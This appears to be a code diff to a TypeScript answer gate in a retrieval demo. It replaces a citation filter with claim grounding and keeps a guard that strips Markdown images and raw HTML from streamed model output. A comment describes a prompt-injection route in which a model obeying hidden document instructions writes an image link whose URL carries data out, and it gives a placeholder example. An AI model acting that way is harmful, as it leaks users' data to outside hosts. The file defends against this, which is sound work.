@@ -1,72 +1,9 @@
-// The gate between the model's answer and the browser. The answer cites passages
-// as `[n]`; only handles that survived verification may reach the browser. A
-// handle the model invented, or one the verifier dropped, is removed from the
-// text as it streams. A token split across chunks (`[1` then `2]`) is held until
-// it can be judged, so nothing partial leaks through.
-
-const TOKEN = /^\[(\d{1,3}(?:\s*[,;]\s*\d{1,3})*)\]/u;
-const PREFIX = /^\[[\d\s,;]{0,30}$/u;
-
-export class CitationGate {
-  readonly cited = new Set<number>();
-  /** Handles removed from the text because they were not verified. */
-  removed = 0;
-  #allowed: ReadonlySet<number>;
-  #buffer = "";
-
-  constructor(allowed: ReadonlySet<number>) {
-    this.#allowed = allowed;
-  }
-
-  /** Feeds a delta of the answer; returns the text that may be shown now. */
-  push(delta: string): string {
-    this.#buffer += delta;
-    let out = "";
-    for (;;) {
-      const at = this.#buffer.indexOf("[");
-      if (at < 0) {
-        out += this.#buffer;
-        this.#buffer = "";
-        return out;
-      }
-      out += this.#buffer.slice(0, at);
-      const rest = this.#buffer.slice(at);
-      const match = TOKEN.exec(rest);
-      if (match) {
-        out += this.#judge(match[1]);
-        this.#buffer = rest.slice(match[0].length);
-        continue;
-      }
-      if (PREFIX.test(rest)) {
-        // Could still become a citation: wait for more text.
-        this.#buffer = rest;
-        return out;
-      }
-      out += "[";
-      this.#buffer = rest.slice(1);
-    }
-  }
-
-  /** The end of the answer: whatever is held was not a complete citation. */
-  flush(): string {
-    const rest = this.#buffer;
-    this.#buffer = "";
-    return rest;
-  }
-
-  #judge(list: string): string {
-    const handles = list.split(/[,;]/u).map((n) => Number.parseInt(n, 10));
-    const kept = handles.filter((n) => this.#allowed.has(n));
-    this.removed += handles.length - kept.length;
-    for (const n of kept) this.cited.add(n);
-    return kept.map((n) => `[${n}]`).join("");
-  }
-}
-
 // A model that obeys instructions hidden in a document could write a Markdown image
 // whose address carries data out (`![x](https://host/?d=…)`), or raw HTML. The answer
 // is plain Markdown for the demo's renderer: images and raw tags are removed here, as
 // the answer streams, whatever the renderer later does. Partial tokens are held back.
+import { ClaimGrounder } from "./grounding.ts";
+
 const IMAGE_FULL = /^!\[[^\]\n]{0,300}\]\([^)\n]{0,1000}\)/u;
 const IMAGE_PREFIX = /^!(?:\[[^\]\n]{0,300}(?:\](?:\([^)\n]{0,1000})?)?)?$/u;
 const TAG_FULL = /^<\/?[A-Za-z][^<>]{0,300}>/u;
@@ -152,14 +89,18 @@ export class AbstentionGate {
   }
 }
 
-/** Everything the answer passes through on its way to the browser. */
+/**
+ * Everything the answer passes through on its way to the browser, in this order: the abstention
+ * sentinel, then Markdown images and HTML are removed (so that only what a reader sees can carry a
+ * marker), then only grounded claims are kept (see grounding.ts).
+ */
 export class AnswerGate {
   readonly abstention = new AbstentionGate();
-  readonly citations: CitationGate;
   readonly markdown = new MarkdownGuard();
+  readonly claims: ClaimGrounder;
 
   constructor(allowed: ReadonlySet<number>) {
-    this.citations = new CitationGate(allowed);
+    this.claims = new ClaimGrounder(allowed);
   }
 
   /** The answer was the sentinel: the caller writes the fixed refusal in its place. */
@@ -167,20 +108,27 @@ export class AnswerGate {
     return this.abstention.abstained;
   }
 
+  /** The verified handles of the published text, and only those. */
   get cited(): ReadonlySet<number> {
-    return this.citations.cited;
+    return this.claims.handles;
   }
 
+  /** Claims left out because no verified passage backs them. */
   get removed(): number {
-    return this.citations.removed;
+    return this.claims.removed;
+  }
+
+  /** Whether any grounded claim has been published. */
+  get grounded(): boolean {
+    return this.claims.published;
   }
 
   push(delta: string): string {
-    return this.markdown.push(this.citations.push(this.abstention.push(delta)));
+    return this.claims.push(this.markdown.push(this.abstention.push(delta)));
   }
 
   flush(): string {
-    const held = this.abstention.flush();
-    return this.markdown.push(this.citations.push(held) + this.citations.flush()) + this.markdown.flush();
+    const visible = this.markdown.push(this.abstention.flush()) + this.markdown.flush();
+    return this.claims.push(visible) + this.claims.flush();
   }
 }
